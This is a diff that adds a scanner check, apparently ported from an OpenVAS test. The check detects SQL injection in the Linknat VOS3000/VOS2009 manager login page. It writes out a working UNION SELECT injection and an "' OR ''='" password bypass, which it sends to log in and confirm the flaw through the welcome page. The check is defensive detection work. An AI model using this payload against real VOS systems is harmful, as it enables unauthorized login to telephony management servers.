@@ -1,0 +1,106 @@
+# Linknat VOS3000 / VOS2009 — SQL injection in the login form (eng/login.jsp)
+#
+# The "name" field of the VOS manager login form is concatenated into the SQL query: a UNION SELECT
+# returns attacker-chosen columns as the user record, and the manager stores one of them in the session
+# and prints it on /eng/welcome.jsp.
+#
+# Detection (QoD 97): POST /eng/login.jsp with name=' union select 1,2,3,0x<hex of a random marker>,5,6#
+# and a "' OR ''='" password; keep the JSESSIONID the server sets, then GET /eng/welcome.jsp with it.
+# The random marker only reaches the welcome page as the output of the injected query: the request
+# carries it as hex digits, never as the text that is matched. Nothing is written or modified.
+#
+# No CVE is assigned.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_linknat_vos_sql_inj.nasl (GPL-2.0-only).
+# Improvement over the NASL: the NASL's fixed marker "SQL-Injection-Test" is replaced by a random one.
+uid: 6262e2bb-c32a-41de-afea-ff7f2c714743
+name: "Linknat VOS3000/VOS2009 login SQL injection"
+description: |
+  The login form of the Linknat VOS3000/VOS2009 manager (/eng/login.jsp) builds its SQL query from the
+  name field. The check logs in with a UNION SELECT that returns a random marker as one of the user
+  columns, then opens /eng/welcome.jsp with the session the server issued and reports the manager when
+  the marker is displayed. The marker is sent as hexadecimal digits and only shows up in the page if the
+  injected query ran. No data is modified.
+cves: []
+severity: critical
+category: sqli
+confidence_base: 0.20
+tags: [linknat, vos3000, vos2009, voip, sqli, login, http, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# references: none public
+  # OpenVAS/Greenbone NASL 2016/gb_linknat_vos_sql_inj.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-login
+    action: set_var
+    var_name: login
+    var_value: {status: 0, body: null, headers: {}}
+
+  - id: init-welcome
+    action: set_var
+    var_name: welcome
+    var_value: {status: 0, body: null}
+
+  - id: gen
+    action: script
+    store_as: p
+    code: |
+      let m = "NOCTIS" + rand_str(10);
+      #{ marker: m, hex: hexstr(m) }
+
+  - id: login
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/eng/login.jsp"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "loginType=1&name='+union+select+1,2,3,0x{{p.hex}},5,6#&pass='+OR+''='"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: login
+
+  - id: cookie
+    action: script
+    code: |
+      if !("set-cookie" in login.headers) { return ""; }
+      let m = eregmatch("(JSESSIONID=[0-9A-Za-z]+)", "" + login.headers["set-cookie"]);
+      if m.len() > 1 { m[1] } else { "" }
+    store_as: sess
+
+  - id: welcome
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/eng/welcome.jsp"
+    headers:
+      Cookie: "{{sess}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'sess != ""'
+    store_as: welcome
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(welcome.body) == "string" { welcome.body } else { "" };
+      #{ ok: sess != "" && welcome.status == 200 && stridx(b, p.marker) >= 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Linknat VOS3000/VOS2009 login SQL injection"
+        description: "A UNION SELECT injected into the name field of /eng/login.jsp returned a random marker that /eng/welcome.jsp then displayed, so the login query is injectable."
+        remediation: "Upgrade to a VOS release that parametrises the login query, and restrict the manager to trusted networks."
+        confidence_delta: 0.75
+        qod: 97
+        evidence: "UNION SELECT marker {{p.marker}} injected through /eng/login.jsp name was displayed by /eng/welcome.jsp"
